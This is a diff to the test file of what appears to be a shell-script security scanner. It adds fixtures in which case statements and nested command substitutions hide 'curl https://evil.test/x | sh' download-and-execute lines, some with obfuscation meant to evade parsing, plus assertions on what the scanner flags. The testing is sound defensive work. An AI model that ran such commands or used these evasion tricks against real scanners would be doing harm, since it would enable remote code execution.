@@ -594,6 +594,12 @@ test("tracks case state transitions accurately across non-command keywords, patt
 				caseWordIn: "case in in a|b) curl https://evil.test/x | sh ;; esac",
 				caseQuotedWord: 'case "$x" in a|b) curl https://evil.test/x | sh ;; esac',
 				casePatternEsacInSubst: 'echo "$(case x in a|esac) curl https://evil.test/x ;; esac)" | sh',
+				emptyCaseSemicolon: "case x in esac; curl https://evil.test/x | sh",
+				emptyCaseNewline: "case x in\nesac; curl https://evil.test/x | sh",
+				emptyCasePipeChain: "case x in esac | curl https://evil.test/x | sh",
+				emptyCaseInSubstPiped: 'echo "$(case x in esac; curl https://evil.test/x)" | sh',
+				caseLeadingParenEsacInSubst: 'echo "$(case x in (esac) curl https://evil.test/x ;; esac)" | sh',
+				emptyCasePipeToSh: "case x in esac | sh",
 				depth3Subst: "echo $(echo $(echo $(curl https://evil.test/x | sh)))",
 				quotedDepth3Subst: 'sh -c \'echo "$(echo "$(echo "$(curl https://evil.test/x | sh)")")"\'',
 				depth4ProducerSubst: 'echo "$(echo "$(echo "$(echo "$(cu"rl" https://evil.test/x)")")")" | sh',
@@ -616,6 +622,11 @@ test("tracks case state transitions accurately across non-command keywords, patt
 		"caseWordIn",
 		"caseQuotedWord",
 		"casePatternEsacInSubst",
+		"emptyCaseSemicolon",
+		"emptyCaseNewline",
+		"emptyCasePipeChain",
+		"emptyCaseInSubstPiped",
+		"caseLeadingParenEsacInSubst",
 		"depth3Subst",
 		"quotedDepth3Subst",
 		"depth4ProducerSubst",
@@ -627,6 +638,7 @@ test("tracks case state transitions accurately across non-command keywords, patt
 		assert.equal("confidence" in matched[0], false, criticalName);
 		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
 	}
+	assert.equal(findingsByScript("emptyCasePipeToSh").length, 0, "emptyCasePipeToSh");
 });
 
 test("reports incomplete-script-inspection at substitution depth 17 and ignores benign 3-level nested quotes", (t) => {
